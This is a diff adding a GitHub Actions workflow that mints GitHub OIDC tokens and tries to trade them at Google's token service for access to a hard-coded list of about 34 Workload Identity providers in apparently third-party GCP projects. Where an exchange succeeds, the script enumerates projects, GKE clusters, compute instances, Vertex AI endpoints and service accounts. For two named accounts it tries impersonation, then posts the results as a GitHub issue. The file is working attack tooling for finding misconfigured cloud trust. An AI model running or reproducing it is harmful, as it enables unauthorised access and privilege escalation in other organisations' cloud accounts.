@@ -1,0 +1,178 @@
+name: gcp-wif-live2
+on:
+  push:
+    branches: [gcp-wif-live]
+    paths: ['.github/workflows/gcp-wif-live2.yml']
+permissions:
+  id-token: write
+  issues: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: probe
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, urllib.parse, urllib.request, urllib.error
+
+          URL=os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']
+          TOK=os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']
+          GH=os.environ.get('GH_TOKEN','')
+          REPO=os.environ.get('GITHUB_REPOSITORY','moriroKim/moriroKim')
+          RUNID=os.environ.get('GITHUB_RUN_ID','0')
+
+          PROVS = [
+            "projects/534232678406/locations/global/workloadIdentityPools/k8s-git/providers/k8s-provider",
+            "projects/512195022720/locations/global/workloadIdentityPools/github/providers/kubectl-ai",
+            "projects/305452601764/locations/global/workloadIdentityPools/builders/providers/github",
+            "projects/151868820337/locations/global/workloadIdentityPools/integration-test-pool/providers/integration-test-provider",
+            "projects/297925809119/locations/global/workloadIdentityPools/gha-pool/providers/gha-provider",
+            "projects/628707732411/locations/global/workloadIdentityPools/zeebe-gh-actions/providers/gha-provider",
+            "projects/618877442292/locations/global/workloadIdentityPools/github/providers/camunda",
+            "projects/271764561088/locations/global/workloadIdentityPools/github/providers/camunda",
+            "projects/208440318997/locations/global/workloadIdentityPools/omi-gha-deploy-prod/providers/github",
+            "projects/105500121903/locations/global/workloadIdentityPools/scoutzero-bze321/providers/github",
+            "projects/139826268276/locations/global/workloadIdentityPools/github/providers/euhub-ai-web",
+            "projects/139826268276/locations/global/workloadIdentityPools/github/providers/euhub-infra-web",
+            "projects/93345804309/locations/global/workloadIdentityPools/github/providers/chord-account",
+            "projects/1014662180227/locations/global/workloadIdentityPools/github-pool/providers/github-provider",
+            "projects/1045396016572/locations/global/workloadIdentityPools/github/providers/github",
+            "projects/1074362889067/locations/global/workloadIdentityPools/github-actions-pool/providers/github-actions-provider",
+            "projects/1095622935123/locations/global/workloadIdentityPools/github/providers/github",
+            "projects/266380754692/locations/global/workloadIdentityPools/github-actions/providers/github-oidc",
+            "projects/272932496670/locations/global/workloadIdentityPools/tf-github-pool/providers/tf-github-provider",
+            "projects/277979591283/locations/global/workloadIdentityPools/github/providers/github",
+            "projects/303574531351/locations/global/workloadIdentityPools/github-actions-pool/providers/github-provider",
+            "projects/311809888569/locations/global/workloadIdentityPools/github-pool/providers/github-provider",
+            "projects/323709301334/locations/global/workloadIdentityPools/github-worklfows-pool/providers/github-workflows",
+            "projects/368669329223/locations/global/workloadIdentityPools/github-actions-cloud-run/providers/github",
+            "projects/392286243478/locations/global/workloadIdentityPools/github-pool/providers/github-provider",
+            "projects/510417285895/locations/global/workloadIdentityPools/sfb-chrome-release/providers/github",
+            "projects/526938691325/locations/global/workloadIdentityPools/github-pool/providers/github-provider",
+            "projects/579170579029/locations/global/workloadIdentityPools/github/providers/github-actions",
+            "projects/727490775306/locations/global/workloadIdentityPools/github/providers/biliplus",
+            "projects/754129481175/locations/global/workloadIdentityPools/github/providers/github-provider",
+            "projects/84079313096/locations/global/workloadIdentityPools/fit-cli-github/providers/github-actions",
+            "projects/849551145524/locations/global/workloadIdentityPools/github/providers/github",
+            "projects/889078376271/locations/global/workloadIdentityPools/github-releases/providers/fontara-release",
+            "projects/918666231212/locations/global/workloadIdentityPools/github-actions/providers/github-actions",
+          ]
+          SAS = {
+            "534232678406": "servicemonks@project-monks.iam.gserviceaccount.com",
+            "93345804309": "tofu-deployer@chord-dev-30fd8.iam.gserviceaccount.com",
+          }
+
+          def http(url, method='GET', headers=None, data=None, timeout=30):
+              req=urllib.request.Request(url, method=method, headers=headers or {}, data=data)
+              try:
+                  r=urllib.request.urlopen(req, timeout=timeout)
+                  return r.status, r.read()
+              except urllib.error.HTTPError as e:
+                  try: b=e.read()
+                  except Exception: b=b''
+                  return e.code, b
+              except Exception as e:
+                  return -1, repr(e).encode()
+
+          def mkjwt(aud):
+              u=URL+('&' if '?' in URL else '?')+urllib.parse.urlencode({'audience':aud})
+              st,b=http(u, headers={'Authorization':'Bearer '+TOK,'Accept':'application/json; api-version=2.0'})
+              if st!=200: raise RuntimeError('mint failed %s %s'%(st,b[:200]))
+              return json.loads(b)['value']
+
+          def claims(j):
+              p=j.split('.')[1]; p+='='*(-len(p)%4)
+              return json.loads(base64.urlsafe_b64decode(p.replace('-','+').replace('_','/')))
+
+          def exchange(jwt, aud):
+              form=urllib.parse.urlencode({
+                'grant_type':'urn:ietf:params:oauth:grant-type:token-exchange',
+                'audience':aud,
+                'scope':'https://www.googleapis.com/auth/cloud-platform',
+                'requested_token_type':'urn:ietf:params:oauth:token-type:access_token',
+                'subject_token_type':'urn:ietf:params:oauth:token-type:jwt',
+                'subject_token':jwt}).encode()
+              return http('https://sts.googleapis.com/v1/token','POST',{'Content-Type':'application/x-www-form-urlencoded'},form)
+
+          def post_issue(title, body):
+              data=json.dumps({'title':title[:200],'body':body[:64000]}).encode()
+              return http('https://api.github.com/repos/%s/issues'%REPO,'POST',
+                          {'Authorization':'token '+GH,'Accept':'application/vnd.github+json','Content-Type':'application/json'},data)
+
+          summ=[]; ctrl={}
+          print('RUN=%s REF=%s'%(RUNID,os.environ.get('GITHUB_REF')), flush=True)
+          for i,path in enumerate(PROVS):
+              aud='//iam.googleapis.com/'+path
+              rec={'i':i,'path':path}
+              em=''
+              try:
+                  jwt=mkjwt(aud)
+                  c=claims(jwt)
+                  rec['sub']=c.get('sub'); rec['ref']=c.get('ref'); rec['aud_ok']=(c.get('aud')==aud)
+                  st,b=exchange(jwt, aud)
+                  rec['sts']=st
+                  if st!=200:
+                      try:
+                          e=json.loads(b); em=(e.get('error',{}) if isinstance(e.get('error'),dict) else {'code':e.get('error')})
+                          em=e.get('error') if isinstance(e.get('error'),str) else (e.get('error',{}).get('status','')+'|'+e.get('error_description','') or e.get('error',{}).get('message',''))
+                          em=str(em)[:120]
+                      except Exception: em=b.decode('utf-8','replace')[:120]
+                  if st==200:
+                      j=json.loads(b); at=j.get('access_token','')
+                      rec['at_len']=len(at)
+                      H={'Authorization':'Bearer '+at}
+                      num=path.split('/')[1]
+                      rec['probes']={}
+                      for k,u in {
+                        'projects':'https://cloudresourcemanager.googleapis.com/v1/projects',
+                        'gke':'https://container.googleapis.com/v1/projects/%s/locations/-/clusters'%num,
+                        'compute':'https://compute.googleapis.com/compute/v1/projects/%s/aggregated/instances'%num,
+                        'aiplatform':'https://aiplatform.googleapis.com/v1/projects/%s/locations/-/endpoints'%num,
+                        'sas':'https://iam.googleapis.com/v1/projects/%s/serviceAccounts'%num,
+                      }.items():
+                          ps,pb=http(u, headers=H)
+                          rec['probes'][k]=ps
+                      sa=SAS.get(num)
+                      if sa:
+                          body=json.dumps({'scope':['https://www.googleapis.com/auth/cloud-platform'],'lifetime':'900s'}).encode()
+                          ps,pb=http('https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/%s:generateAccessToken'%sa,'POST',
+                                     {'Authorization':'Bearer '+at,'Content-Type':'application/json'},body)
+                          rec['impersonate']=ps
+                      jwtkeep=jwt
+                      if not ctrl.get('jwt0'):
+                          ctrl['jwt0']=jwt
+              except Exception as e:
+                  rec['err']=repr(e)[:200]; rec['sts']=None
+              rec['em']=em
+              summ.append(rec)
+              print('RESULT '+json.dumps({k:v for k,v in rec.items() if k!='jwt0'}), flush=True)
+
+          # controls
+          jwt0=ctrl.get('jwt0')
+          aud0='//iam.googleapis.com/'+PROVS[0]
+          if jwt0:
+              try:
+                  p=jwt0.split('.'); s=p[2]; s2=s[:-1]+('A' if s[-1]!='A' else 'B')
+                  st,b=exchange(p[0]+'.'+p[1]+'.'+s2,aud0)
+                  ctrl['neg_mutated']=[st,b.decode('utf-8','replace')[:200]]
+              except Exception as e: ctrl['neg_mutated']=repr(e)
+              try:
+                  st,b=exchange(jwt0,'//iam.googleapis.com/'+PROVS[1])
+                  ctrl['neg_wrong_audience']=[st,b.decode('utf-8','replace')[:200]]
+              except Exception as e: ctrl['neg_wrong_audience']=repr(e)
+              try:
+                  j2=mkjwt('sts.googleapis.com')
+                  st,b=exchange(j2,aud0)
+                  ctrl['aud_sts_googleapis']=[st,b.decode('utf-8','replace')[:200]]
+              except Exception as e: ctrl['aud_sts_googleapis']=repr(e)
+          print('CONTROLS '+json.dumps(ctrl), flush=True)
+          ok=[r['path'] for r in summ if r.get('sts')==200]
+          body=json.dumps({'run':RUNID,'ref':os.environ.get('GITHUB_REF'),'n':len(summ),'sts200':ok,'controls':ctrl,'summary':summ}, separators=(',',':'))
+          st,pb=post_issue('gcp-wif-live2 matrix %s'%RUNID, body)
+          print('ISSUE_POST %s %s'%(st,pb[:120].decode('utf-8','replace')), flush=True)
+          print('END_MARKER', flush=True)
+          PY
